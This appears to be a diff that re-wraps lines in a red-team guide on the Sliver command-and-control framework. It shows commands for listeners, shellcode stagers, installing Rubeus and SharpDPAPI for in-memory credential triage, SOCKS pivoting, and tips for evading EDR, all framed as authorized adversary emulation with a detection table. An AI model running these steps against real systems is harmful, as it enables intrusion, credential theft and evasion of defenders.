@@ -28,21 +28,42 @@ mitre_attack:
 
 ## Overview
 
-Sliver is an open-source, cross-platform adversary emulation and command-and-control (C2) framework developed by BishopFox (<https://github.com/BishopFox/sliver>). It is written in Go and is widely used by red teams as a modern, open alternative to commercial frameworks such as Cobalt Strike. Sliver supports two implant interaction models: **sessions** (interactive, real-time) and **beacons** (asynchronous check-in with configurable jitter), and it speaks C2 over Mutual TLS (mTLS), WireGuard, HTTP(S), and DNS. Each implant is dynamically compiled with per-binary, asymmetric encryption keys, so no two implants share static signatures.
+Sliver is an open-source, cross-platform adversary emulation and
+command-and-control (C2) framework developed by BishopFox
+(<https://github.com/BishopFox/sliver>). It is written in Go and is widely used
+by red teams as a modern, open alternative to commercial frameworks such as
+Cobalt Strike. Sliver supports two implant interaction models: **sessions**
+(interactive, real-time) and **beacons** (asynchronous check-in with
+configurable jitter), and it speaks C2 over Mutual TLS (mTLS), WireGuard,
+HTTP(S), and DNS. Each implant is dynamically compiled with per-binary,
+asymmetric encryption keys, so no two implants share static signatures.
 
-Sliver also ships an **armory** — an alias and extension package manager that installs third-party tooling such as Beacon Object Files (BOFs) and .NET assemblies (e.g., `sharpdpapi`, `seatbelt`, `rubeus`) for in-memory execution. Because Sliver has been adopted by real threat actors (documented by Cybereason, Microsoft, and others), exercising it during sanctioned engagements is valuable both for emulating realistic adversary tradecraft and for validating that defensive controls (EDR, network detection, DNS monitoring) catch its C2 channels. This skill covers deploying the server, generating implants, managing listeners, running post-exploitation, and pivoting through compromised hosts.
+Sliver also ships an **armory** — an alias and extension package manager that
+installs third-party tooling such as Beacon Object Files (BOFs) and .NET
+assemblies (e.g., `sharpdpapi`, `seatbelt`, `rubeus`) for in-memory execution.
+Because Sliver has been adopted by real threat actors (documented by Cybereason,
+Microsoft, and others), exercising it during sanctioned engagements is valuable
+both for emulating realistic adversary tradecraft and for validating that
+defensive controls (EDR, network detection, DNS monitoring) catch its C2
+channels. This skill covers deploying the server, generating implants, managing
+listeners, running post-exploitation, and pivoting through compromised hosts.
 
 ## When to Use
 
-- When conducting an authorized red-team engagement that requires a resilient, multi-protocol C2 channel
-- When emulating a specific threat actor's TTPs that include Sliver (per CTI reporting) during a purple-team exercise
-- When validating that EDR and network monitoring detect mTLS/HTTPS/DNS beaconing
+- When conducting an authorized red-team engagement that requires a resilient,
+  multi-protocol C2 channel
+- When emulating a specific threat actor's TTPs that include Sliver (per CTI
+  reporting) during a purple-team exercise
+- When validating that EDR and network monitoring detect mTLS/HTTPS/DNS
+  beaconing
 - When demonstrating post-exploitation and lateral movement impact for a report
 
 ## Prerequisites
 
-- A dedicated Linux redirector/team-server host (Sliver server runs on Linux/macOS/Windows; Linux is standard)
-- Root or sudo for binding privileged ports (443/53) and installing the multiplayer daemon
+- A dedicated Linux redirector/team-server host (Sliver server runs on
+  Linux/macOS/Windows; Linux is standard)
+- Root or sudo for binding privileged ports (443/53) and installing the
+  multiplayer daemon
 - Outbound/inbound network reachability matching the chosen C2 protocol
 - Familiarity with Active Directory and post-exploitation concepts
 - Signed authorization / rules of engagement
@@ -110,7 +131,8 @@ sliver > new-operator --name operator1 --lhost teamserver.example.com --save ./o
 sliver > multiplayer --lport 31337
 ```
 
-Distribute `operator1.cfg` to teammates, who import it with the standalone client:
+Distribute `operator1.cfg` to teammates, who import it with the standalone
+client:
 
 ```bash
 ./sliver-client import ./operator1.cfg
@@ -119,7 +141,8 @@ Distribute `operator1.cfg` to teammates, who import it with the standalone clien
 
 ### Step 3: Start C2 listeners
 
-Start one or more listeners. mTLS is the most robust; HTTPS blends with web traffic; DNS is the stealthiest egress for restrictive networks:
+Start one or more listeners. mTLS is the most robust; HTTPS blends with web
+traffic; DNS is the stealthiest egress for restrictive networks:
 
 ```
 # Mutual TLS listener on 443
@@ -171,7 +194,8 @@ sliver > implants rm IMPLANT_NAME
 
 ### Step 5: Stage implants (optional)
 
-Host a stager for size-constrained delivery. First start a stage listener, then generate a matching stager:
+Host a stager for size-constrained delivery. First start a stage listener, then
+generate a matching stager:
 
 ```
 sliver > profiles new --mtls teamserver.example.com:443 --format shellcode --os windows --arch amd64 win-stage
@@ -236,7 +260,8 @@ sliver > armory install all         # or: armory install rubeus / sharpdpapi / e
 sliver > armory update
 ```
 
-Once installed, the alias/extension is available inside a session as a first-class command:
+Once installed, the alias/extension is available inside a session as a
+first-class command:
 
 ```
 sliver (SESSION) > sharp-dpapi triage
@@ -246,7 +271,8 @@ sliver (SESSION) > inline-execute-assembly /opt/tools/Seatbelt.exe -group=all
 
 ### Step 9: Pivot into segmented networks
 
-Sliver supports named-pipe and TCP pivots plus SOCKS/port-forwarding for tooling:
+Sliver supports named-pipe and TCP pivots plus SOCKS/port-forwarding for
+tooling:
 
 ```
 # Start a SOCKS5 proxy over the implant for proxychains-driven tools
@@ -290,17 +316,22 @@ sliver > implants rm IMPLANT_NAME
 | DNS | DNS resolution | High-entropy/long subdomain queries, TXT volume |
 | WireGuard | VPN traffic | Unexpected UDP tunnels from workstations |
 
-- Prefer **beacons with jitter** over interactive sessions to reduce timing regularity.
-- Avoid `shell` — it spawns `cmd.exe`/`powershell.exe` children that EDR flags; prefer `execute` and inline assemblies.
-- Use redirectors (nginx/Apache) in front of HTTP(S) listeners so the team server IP is never exposed.
+- Prefer **beacons with jitter** over interactive sessions to reduce timing
+  regularity.
+- Avoid `shell` — it spawns `cmd.exe`/`powershell.exe` children that EDR flags;
+  prefer `execute` and inline assemblies.
+- Use redirectors (nginx/Apache) in front of HTTP(S) listeners so the team
+  server IP is never exposed.
 
 ## Validation Criteria
 
 - [ ] Sliver server console launches and `version` reports the installed build
 - [ ] At least one listener (mTLS/HTTPS/DNS) is running and visible in `jobs`
-- [ ] A session implant and a beacon implant are generated for the target OS/arch
+- [ ] A session implant and a beacon implant are generated for the target
+  OS/arch
 - [ ] An implant calls back and appears in `sessions`/`beacons`
-- [ ] Post-exploitation commands (`info`, `whoami`, `screenshot`) execute successfully
+- [ ] Post-exploitation commands (`info`, `whoami`, `screenshot`) execute
+  successfully
 - [ ] An armory extension is installed and executed in-memory
 - [ ] A SOCKS proxy or port-forward is established for pivoting
 - [ ] Implants killed, listeners stopped, and artifacts removed at cleanup
